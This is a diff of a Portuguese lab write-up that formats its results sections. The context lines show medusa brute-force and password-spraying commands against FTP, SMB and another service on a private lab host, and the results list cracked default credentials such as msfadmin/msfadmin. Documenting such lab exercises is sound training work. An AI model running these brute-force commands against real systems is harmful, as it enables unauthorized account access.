@@ -95,8 +95,8 @@ medusa -h 192.168.56.X -U wordlists/users.txt -P wordlists/passwords.txt -M ftp
  
 ### Resultado
  
-Usuário encontrado: user
-Senha descoberta: msfadmin
+- Usuário encontrado: user
+- Senha descoberta: msfadmin
  
 📸 Evidência:
 
@@ -124,8 +124,8 @@ medusa -h 192.168.56.X -U wordlists/users.txt -P wordlists/passwords.txt \
  
 ### Resultado
  
-Usuário encontrado: admin
-Senha descoberta: password
+- Usuário encontrado: admin
+- Senha descoberta: password
  
 📸 Evidência: 
 
@@ -154,8 +154,8 @@ medusa -h 192.168.56.X -U wordlists/smb_users.txt -p wordlists/senhas_spray.txt 
  
 ### Resultado
  
-Usuário encontrado: msfadmin
-Senha descoberta: msfadmin
+- Usuário encontrado: msfadmin
+- Senha descoberta: msfadmin
  
 📸 Evidência: 
 
